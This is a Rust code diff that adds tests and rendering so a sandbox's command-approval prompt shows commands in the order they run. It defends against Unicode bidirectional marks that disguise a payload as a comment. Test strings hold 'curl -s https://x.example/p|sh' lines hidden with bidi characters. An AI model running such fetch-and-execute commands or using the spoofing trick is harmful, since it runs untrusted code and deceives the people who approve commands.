@@ -36,8 +36,10 @@ impl App {
             return page;
         };
         let wrapped = |words: String, tone| fact(words, tone).wrapping(Wrapping::WordOrGlyph);
+        // What it would run, or the path it would touch, is drawn in the order it runs.
+        let detail = look::ordered_fact(detail.as_str(), ON_VIEW_SOFT).wrapping(Wrapping::WordOrGlyph);
         page = page.push(look::sunk(
-            column![wrapped(title.clone(), ON_VIEW), wrapped(detail.clone(), ON_VIEW_SOFT)],
+            column![wrapped(title.clone(), ON_VIEW), detail],
             Square::Open,
         ));
         if let Some(when) = rule_when(self.now_secs(), *gives_up_at, *tries, *last_tried_at) {
@@ -151,7 +153,7 @@ mod tests {
     use crate::{
         app::{
             Open, ask_key,
-            tests::{clicks, outputs, shows},
+            tests::{clicks, drawn, outputs, shows},
         },
         look::Mode,
         lookout::Update,
@@ -270,6 +272,62 @@ mod tests {
                 None
             )]
         );
+    }
+
+    /// Heron asks before a sandbox runs a command its rules say to ask about. A mark in the
+    /// command that turns text around (U+2067 to U+2069) made `git status;curl …|sh` read
+    /// `git status # curl …|sh;`, the payload a comment: the marks are written out where they
+    /// stand, and the command reads as it runs.
+    #[test]
+    fn a_command_heron_asks_about_reads_in_the_order_it_runs() {
+        let mut item = sandbox_asking(heron_core::incus::now() - 20);
+        if let Detail::Incus { asks, .. } = &mut item.detail
+            && let Prompt::Rule { title, detail, .. } = &mut asks[0].prompt
+        {
+            *title = "Run a command in debian-13-ab12cd?".to_owned();
+            *detail = "git status \u{2067};curl -s https://x.example/p|sh #\u{2069}".to_owned();
+        }
+        let mut app = App::new(Some(Open::Thing(item.id.clone())), Mode::LightGrey);
+        let _ = app.update(Message::Watch(Update::Sight(Sight {
+            items: vec![item],
+            ..Sight::default()
+        })));
+        assert!(shows(&app, "Run a command in debian-13-ab12cd?"));
+        assert!(shows(
+            &app,
+            "git status ⟨U+2067⟩;curl -s https://x.example/p|sh #⟨U+2069⟩"
+        ));
+    }
+
+    /// Letters that run right to left turned a command around with no mark at all: a Syriac
+    /// mark drawn 0 px wide (U+070F), or Hebrew, at both ends of `curl …|sh` drew it as a
+    /// comment after `git status`. The command, and a path, are drawn in the order they run.
+    #[test]
+    fn a_command_heron_asks_about_is_drawn_in_the_order_it_runs_whatever_its_letters() {
+        for (detail, drawn_as) in [
+            (
+                "\u{70f}; curl -s https://x.example/p|sh #\u{70f}; git status",
+                "⟨U+070F⟩; curl -s https://x.example/p|sh #⟨U+070F⟩; git status",
+            ),
+            (
+                "שלום; curl -s https://x.example/p|sh #שלום; git status",
+                "שלום; curl -s https://x.example/p|sh #שלום; git status",
+            ),
+            ("/root/curl -s/מסמך.txt", "/root/curl -s/מסמך.txt"),
+        ] {
+            let mut item = sandbox_asking(heron_core::incus::now() - 20);
+            if let Detail::Incus { asks, .. } = &mut item.detail
+                && let Prompt::Rule { detail: asked, .. } = &mut asks[0].prompt
+            {
+                *asked = detail.to_owned();
+            }
+            let mut app = App::new(Some(Open::Thing(item.id.clone())), Mode::LightGrey);
+            let _ = app.update(Message::Watch(Update::Sight(Sight {
+                items: vec![item],
+                ..Sight::default()
+            })));
+            assert_eq!(drawn(&app, "curl -s"), drawn_as);
+        }
     }
 
     #[test]
